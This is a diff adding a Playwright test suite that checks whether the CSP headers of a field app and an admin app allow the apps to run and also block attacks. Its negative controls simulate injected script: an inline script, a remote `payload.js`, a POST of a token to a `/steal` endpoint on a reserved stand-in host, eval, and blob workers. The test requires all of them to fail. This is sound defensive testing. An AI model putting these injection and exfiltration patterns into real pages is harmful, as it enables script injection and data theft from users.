@@ -1,0 +1,285 @@
+import type { Page } from "@playwright/test";
+import { expect, test, type CspGuard } from "../tests/fixtures";
+import { enableSemantics, gotoAppRoot } from "../tests/helpers";
+import {
+  ADMIN_ORIGIN,
+  APP_ORIGIN,
+  AUTH_ORIGIN,
+  startStubGateway,
+  type StubGateway,
+} from "./stub-gateway";
+
+/**
+ * Both web apps work under the CSP their images enforce, and the CSP really
+ * blocks (#462, NFR-SEC-1, NFR-TST-1).
+ *
+ * Two halves, and neither means much alone. The flows drive the real bundles
+ * from the real images (wasm, workers, sign-in, sync, map tiles) while
+ * `fixtures.ts` fails the test on any violation. The negative controls try what
+ * an injected script would try, on the same live pages, and require the browser
+ * to refuse; without them a policy that never applied would pass the first half.
+ */
+const pwaUpstream = process.env.CSP_PWA_UPSTREAM;
+const adminUpstream = process.env.CSP_ADMIN_UPSTREAM;
+
+let gateway: StubGateway;
+
+test.beforeAll(async () => {
+  if (!pwaUpstream || !adminUpstream) {
+    throw new Error("set CSP_PWA_UPSTREAM and CSP_ADMIN_UPSTREAM to the two running web images");
+  }
+  gateway = await startStubGateway({ pwa: pwaUpstream, admin: adminUpstream });
+});
+
+test.afterAll(() => gateway?.close());
+
+// Reserved (RFC 6761), so it can never become a host either app legitimately
+// calls. Answered with a permissive 200 by `routeForbiddenHost`, so the only
+// thing that can stop a request to it is the policy.
+const FORBIDDEN_ORIGIN = "https://csp-negative-control.invalid";
+
+async function routeForbiddenHost(page: Page): Promise<string[]> {
+  const reached: string[] = [];
+  await page.route(`${FORBIDDEN_ORIGIN}/**`, (route) => {
+    reached.push(route.request().url());
+    return route.fulfill({
+      status: 200,
+      contentType: "text/javascript",
+      headers: {
+        "access-control-allow-origin": "*",
+        "cross-origin-resource-policy": "cross-origin",
+      },
+      body: "window.__forbiddenScriptRan = true;",
+    });
+  });
+  return reached;
+}
+
+/** What an attacker with a foothold in the page would try. All of it must fail. */
+async function expectAttacksBlocked(page: Page, csp: CspGuard) {
+  const reached = await routeForbiddenHost(page);
+  expect(csp.take(), "the app itself violated the policy before the attacks began").toEqual([]);
+
+  const outcome = await page.evaluate(async (origin) => {
+    const settled = (script: HTMLScriptElement) =>
+      new Promise<void>((resolve) => {
+        script.onload = script.onerror = () => resolve();
+        document.head.append(script);
+        // An inline script fires neither event when it is refused.
+        setTimeout(resolve, 2_000);
+      });
+
+    const inline = document.createElement("script");
+    inline.textContent = "window.__inlineScriptRan = true;";
+    await settled(inline);
+
+    const external = document.createElement("script");
+    external.src = `${origin}/payload.js`;
+    external.crossOrigin = "anonymous";
+    await settled(external);
+
+    const exfiltrated = await fetch(`${origin}/steal`, { method: "POST", body: "token" }).then(
+      () => true,
+      () => false,
+    );
+
+    let evaluated = true;
+    try {
+      (0, eval)("1");
+    } catch {
+      evaluated = false;
+    }
+
+    const ran = window as unknown as Record<string, unknown>;
+    return {
+      inlineScriptRan: ran.__inlineScriptRan === true,
+      forbiddenScriptRan: ran.__forbiddenScriptRan === true,
+      exfiltrated,
+      evaluated,
+    };
+  }, FORBIDDEN_ORIGIN);
+
+  expect(outcome).toEqual({
+    inlineScriptRan: false,
+    forbiddenScriptRan: false,
+    exfiltrated: false,
+    evaluated: false,
+  });
+  expect(reached, "a request to a forbidden host left the page").toEqual([]);
+
+  // Refused BY THE POLICY, not for some other reason, and enforced.
+  const seen: string[] = [];
+  await expect
+    .poll(() => {
+      seen.push(
+        ...csp.take().map((violation) => {
+          return `${violation.disposition} ${violation.directive} ${violation.blocked}`;
+        }),
+      );
+      return [...new Set(seen)].sort();
+    })
+    .toEqual(
+      [
+        `enforce connect-src ${FORBIDDEN_ORIGIN}/steal`,
+        "enforce script-src eval",
+        "enforce script-src-elem inline",
+        `enforce script-src-elem ${FORBIDDEN_ORIGIN}/payload.js`,
+      ].sort(),
+    );
+}
+
+async function signInToPwa(page: Page) {
+  await gotoAppRoot(page);
+  await enableSemantics(page);
+  await page.getByRole("button", { name: /sign in/i }).click();
+  await page.waitForURL(/\/home/);
+  await enableSemantics(page);
+  await expect(page.getByRole("heading", { name: "Home" })).toBeVisible();
+}
+
+test("each image sends one enforcing policy naming its own environment", async ({ page }) => {
+  for (const [origin, connectSrc] of [
+    [
+      APP_ORIGIN,
+      `'self' ${AUTH_ORIGIN} https://server.arcgisonline.com https://tile.openstreetmap.org`,
+    ],
+    [ADMIN_ORIGIN, `'self' ${AUTH_ORIGIN} ${APP_ORIGIN}`],
+  ] as const) {
+    const headers = (await page.goto(origin))!.headers();
+    expect(headers["content-security-policy"]).toContain(`connect-src ${connectSrc};`);
+    expect(headers["content-security-policy-report-only"]).toBeUndefined();
+  }
+});
+
+test.describe("field app", () => {
+  test("signs in, opens the local database, syncs and draws a map", async ({ page }) => {
+    const tiles: string[] = [];
+    // Stubbed so no runner asks Esri for a tile; a blocked request never gets here.
+    await page.route("https://server.arcgisonline.com/**", (route) => {
+      tiles.push(route.request().url());
+      return route.fulfill({
+        status: 200,
+        contentType: "image/png",
+        headers: { "access-control-allow-origin": "*" },
+        body: Buffer.from(
+          "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==",
+          "base64",
+        ),
+      });
+    });
+
+    await signInToPwa(page);
+    expect(gateway.hits).toContain(`POST ${AUTH_ORIGIN}/token`);
+    // Sent by PowerSync's worker once its wasm database is open, so the worker,
+    // the wasm and the connection all survived the policy.
+    await expect
+      .poll(() => gateway.hits, { timeout: 60_000 })
+      .toContain(`POST ${APP_ORIGIN}/sync-stream/sync/stream`);
+
+    await page
+      .getByRole("button", { name: /^Apiaries/ })
+      .first()
+      .click();
+    await page.waitForURL(/\/apiaries/);
+    await page.getByRole("button", { name: "Actions" }).click();
+    await page.getByRole("button", { name: "Add apiary" }).click();
+    await enableSemantics(page);
+    await page.getByText("Set on map", { exact: true }).click();
+    await expect.poll(() => tiles.length, { timeout: 30_000 }).toBeGreaterThan(0);
+  });
+
+  test("blocks injected scripts and connections", async ({ page, csp }) => {
+    await signInToPwa(page);
+    await expectAttacksBlocked(page, csp);
+  });
+
+  test("blocks a blob worker, and holds the app's own worker to the policy", async ({
+    page,
+    csp,
+  }) => {
+    const reached = await routeForbiddenHost(page);
+    await signInToPwa(page);
+    const blobWorkerRan = await page.evaluate(
+      () =>
+        new Promise<boolean>((resolve) => {
+          const worker = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"])));
+          worker.onmessage = () => resolve(true);
+          worker.onerror = () => resolve(false);
+        }),
+    );
+    expect(blobWorkerRan).toBe(false);
+    await expect
+      .poll(() => csp.take().map((violation) => violation.directive))
+      .toEqual(["worker-src"]);
+
+    // A worker's policy comes from its own script's response, not from the page.
+    await expect.poll(() => page.workers().length).toBeGreaterThan(0);
+    const connected = await page.workers()[0].evaluate(
+      (url) =>
+        fetch(url).then(
+          () => true,
+          () => false,
+        ),
+      `${FORBIDDEN_ORIGIN}/from-worker`,
+    );
+    expect(connected).toBe(false);
+    expect(reached).toEqual([]);
+    await expect
+      .poll(() => csp.take().map((violation) => [violation.directive, violation.blocked]))
+      .toEqual([["connect-src", `${FORBIDDEN_ORIGIN}/from-worker`]]);
+  });
+
+  test.describe("from the service worker's cache", () => {
+    test.use({ serviceWorkers: "allow" });
+
+    test("still boots offline, still enforcing", async ({ page, context, csp }) => {
+      await gotoAppRoot(page);
+      await page.evaluate(() => navigator.serviceWorker.ready);
+      await page.reload();
+      await page.waitForFunction(() => navigator.serviceWorker.controller !== null);
+
+      await context.setOffline(true);
+      const response = await page.reload();
+      expect(response!.fromServiceWorker()).toBe(true);
+      expect(response!.headers()["content-security-policy"]).toContain(AUTH_ORIGIN);
+      await enableSemantics(page);
+      await expect(page.getByRole("button", { name: /sign in/i })).toBeVisible();
+
+      // Offline a fetch fails anyway, so only the inline half proves anything here.
+      csp.take();
+      const ran = await page.evaluate(() => {
+        const inline = document.createElement("script");
+        inline.textContent = "window.__inlineScriptRan = true;";
+        document.head.append(inline);
+        return "__inlineScriptRan" in window;
+      });
+      expect(ran).toBe(false);
+      await expect
+        .poll(() => csp.take().map((violation) => violation.directive))
+        .toEqual(["script-src-elem"]);
+    });
+  });
+});
+
+test.describe("admin app", () => {
+  async function signInToAdmin(page: Page) {
+    await page.goto(ADMIN_ORIGIN);
+    await page.getByRole("button", { name: "Sign in" }).click();
+    await expect(page.getByRole("heading", { name: "Organization details" })).toBeVisible();
+    await expect(page.getByRole("heading", { name: "Members", exact: true })).toBeVisible();
+  }
+
+  test("signs in and loads the organization and its members", async ({ page }) => {
+    const before = gateway.hits.length;
+    await signInToAdmin(page);
+    await expect(page.getByLabel("Organization name")).toHaveValue("Stub Apiaries");
+    const hits = gateway.hits.slice(before);
+    expect(hits).toContain(`POST ${AUTH_ORIGIN}/token`);
+    expect(hits).toContain(`GET ${APP_ORIGIN}/v1/organizations/me`);
+  });
+
+  test("blocks injected scripts and connections", async ({ page, csp }) => {
+    await signInToAdmin(page);
+    await expectAttacksBlocked(page, csp);
+  });
+});
